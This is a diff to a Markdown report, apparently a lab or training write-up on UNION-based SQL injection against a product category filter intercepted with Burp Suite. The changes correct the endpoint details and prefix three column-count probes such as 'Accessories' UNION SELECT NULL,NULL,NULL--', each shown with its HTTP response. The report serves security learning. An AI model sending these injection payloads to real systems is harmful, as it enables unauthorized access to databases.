@@ -63,9 +63,11 @@ The request was intercepted using Burp Suite Proxy and forwarded to Burp Repeate
 
 **Identified functionality:** Product category filtering
 
-**Endpoint:** `category=Accessories`
+**Endpoint:** `/filter` 
 
 **Parameter:** `category`
+
+**Tested value:** `Accessories`
 
 ## 7. Testing Methodology
    
@@ -112,7 +114,7 @@ I progressively increased the number of NULL values and observed the HTTP respon
 **Test 1 — One column**
 
 ```sql
-' UNION SELECT NULL--
+Accessories' UNION SELECT NULL--
 ```
 
 **Observed response:** HTTP 500 Internal Server Error.
@@ -120,7 +122,7 @@ I progressively increased the number of NULL values and observed the HTTP respon
 **Test 2 — Two columns**
 
 ```sql
-' UNION SELECT NULL,NULL--
+Accessories' UNION SELECT NULL,NULL--
 ```
 
 **Observed response:** HTTP 500 Internal Server Error.
@@ -128,7 +130,7 @@ I progressively increased the number of NULL values and observed the HTTP respon
 **Test 3 — Three columns**
 
 ```sql
-' UNION SELECT NULL,NULL,NULL--
+Accessories' UNION SELECT NULL,NULL,NULL--
 ```
 
 **Observed response:** HTTP 200 OK.
